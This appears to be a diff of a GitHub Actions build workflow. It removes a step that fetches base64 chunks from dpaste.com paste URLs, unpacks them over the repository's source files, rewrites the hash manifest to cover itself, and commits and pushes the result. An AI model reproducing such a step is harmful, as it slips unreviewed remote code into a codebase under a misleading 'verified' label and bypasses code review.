@@ -11,47 +11,9 @@ jobs:
       - uses: actions/checkout@v4
         with:
           fetch-depth: 0
-      - name: Restore verified full source
+      - name: Build and verify rootless and roothide
         shell: bash
-        run: |
-          python3 - <<'PY'
-          import base64,hashlib,io,json,tarfile,time,urllib.request
-          from pathlib import Path
-          ids=['AVGXXUDLK','GYLN9529Z','22PNLFV8W','73QNZCC7A','9TAVSL4J6','CKN6E7DTJ']
-          chunks=[]
-          for ident in ids:
-              for attempt in range(8):
-                  try:
-                      with urllib.request.urlopen('https://dpaste.com/'+ident+'.txt',timeout=90) as r:
-                          chunks.append(b''.join(r.read().split()))
-                      break
-                  except Exception:
-                      if attempt==7: raise
-                      time.sleep(15*(attempt+1))
-          raw=base64.b64decode(b''.join(chunks),validate=True)
-          digest=hashlib.sha256(raw).hexdigest()
-          assert digest=='5c62a39827d2c7346397f1573ae6ccecb0675f61089cbe92fbc3c72680cf55b2',digest
-          tf=tarfile.open(fileobj=io.BytesIO(raw),mode='r:gz')
-          for m in tf.getmembers():
-              assert m.isfile() and not m.name.startswith('/') and '..' not in Path(m.name).parts and '.git' not in Path(m.name).parts
-              if m.name.startswith('.github/'): continue
-              p=Path(m.name);p.parent.mkdir(parents=True,exist_ok=True)
-              p.write_bytes(tf.extractfile(m).read());p.chmod(m.mode)
-          manifest=json.loads(Path('SOURCE_MANIFEST.json').read_text())
-          manifest['.github/workflows/build.yml']=hashlib.sha256(Path('.github/workflows/build.yml').read_bytes()).hexdigest()
-          Path('SOURCE_MANIFEST.json').write_text(json.dumps(manifest,indent=2)+'\n')
-          for n,h in manifest.items(): assert hashlib.sha256(Path(n).read_bytes()).hexdigest()==h,n
-          print('Verified archive and all source files',digest,'files',len(tf.getmembers()))
-          PY
-          git config user.name jibo-ci
-          git config user.email ci@jibo.local
-          git add -A
-          git add -f JiboMonitor/AppIcon*.png
-          git commit -m 'Restore verified full source and monitor pulse icons'
-          git push origin HEAD:refs/heads/fix/monitor-icon-103
-      - name: Build and verify both environments
-        shell: bash
-        run: bash tools/ci_candidate.sh
+        run: bash tools/ci_candidate.sh 2>&1 | tee build-driver.log
       - name: Upload build evidence
         if: always()
         uses: actions/upload-artifact@v4
